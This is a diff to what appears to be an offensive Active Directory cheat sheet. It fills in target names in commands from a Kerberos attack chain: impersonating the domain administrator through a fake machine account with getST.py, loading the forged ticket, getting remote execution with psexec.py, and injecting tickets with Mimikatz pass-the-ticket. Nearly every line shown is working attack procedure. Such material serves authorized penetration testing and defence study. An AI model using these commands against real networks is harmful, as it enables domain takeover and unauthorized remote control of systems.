@@ -221,7 +221,7 @@ getST.py -spn cifs/TARGET.DOMAIN.COM -impersonate administrator DOMAIN/'FAKE$':'
 
 # 4. Use the ticket
 export KRB5CCNAME=administrator.ccache
-psexec.py -k -no-pass DOMAIN/<EMAIL-REDACTED>
+psexec.py -k -no-pass DOMAIN/administrator@TARGET.DOMAIN.COM
 ```
 
 ---
@@ -233,7 +233,7 @@ psexec.py -k -no-pass DOMAIN/<EMAIL-REDACTED>
 ```bash
 # Impacket — use .ccache ticket
 export KRB5CCNAME=/path/to/ticket.ccache
-psexec.py -k -no-pass DOMAIN/<EMAIL-REDACTED>
+psexec.py -k -no-pass DOMAIN/administrator@target.domain.com
 
 # Mimikatz — inject .kirbi ticket into session
 kerberos::ptt ticket.kirbi
